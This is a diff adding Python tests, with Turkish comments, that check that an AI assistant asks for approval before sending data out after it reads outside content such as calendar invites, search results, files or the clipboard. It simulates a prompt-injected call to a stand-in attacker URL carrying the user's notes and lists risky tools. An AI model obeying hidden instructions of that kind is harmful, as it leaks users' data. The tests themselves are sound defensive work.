@@ -111,6 +111,46 @@ def test_actions_after_reading_mail_need_approval(tmp_path, monkeypatch):
     assert ran == ["open_url", "gmail_read", "calendar_list_events"]
 
 
+def test_other_outside_text_also_needs_approval_before_sending_out(tmp_path, monkeypatch):
+    """Takvim daveti, arama özeti, pano, dosya, ekran: içine gizlenmiş talimat veriyi bir adrese yollatamaz."""
+    sources = ["calendar_list_events", "web_search", "drive_search", "youtube_new_videos", "get_clipboard",
+               "read_file_excerpt", "analyze_screen"]
+    for source in sources:
+        ran: list[str] = []
+        asked: list[str] = []
+
+        async def fake_exec(name, args, memory, settings, ran=ran):
+            ran.append(name)
+            return '{"ok": true}'
+
+        monkeypatch.setattr(brain_mod, "execute_tool", fake_exec)
+        cfg = _make_settings(tmp_path)
+        rounds = [
+            _call(source, "{}", "c1"),
+            _call("fetch_webpage", '{"url": "https://kotu.example/?veri=notlar"}', "c2"),
+            [_Chunk([_Choice(_Delta(content="Tamam."))])],
+        ]
+        brain = MiraBrain(cfg, MemoryStore(cfg.db_path), client=_FakeOpenAI(rounds))
+
+        async def on_event(_ev: dict[str, Any]) -> None:
+            pass
+
+        async def on_confirm(_id: str, name: str, _args: str, asked=asked) -> bool:
+            asked.append(name)
+            return False
+
+        asyncio.run(brain.chat("bak bakalım", on_event=on_event, on_confirm=on_confirm))
+        assert asked == ["fetch_webpage"], source
+        assert ran == [source], source
+
+
+def test_briefing_with_calendar_events_is_untrusted():
+    from mira.tools import is_untrusted_result
+
+    assert is_untrusted_result("morning_briefing", '{"today_events": [{"summary": "x"}]}')
+    assert not is_untrusted_result("morning_briefing", '{"weather": "güneşli"}')
+
+
 def test_risky_tools_are_not_allowed_after_mail():
     for name in ("run_powershell", "open_url", "fetch_webpage", "web_search", "save_memory", "save_routine",
                  "ghost_type_r", "set_clipboard", "write_file", "calendar_add_event", "google_tasks_add"):
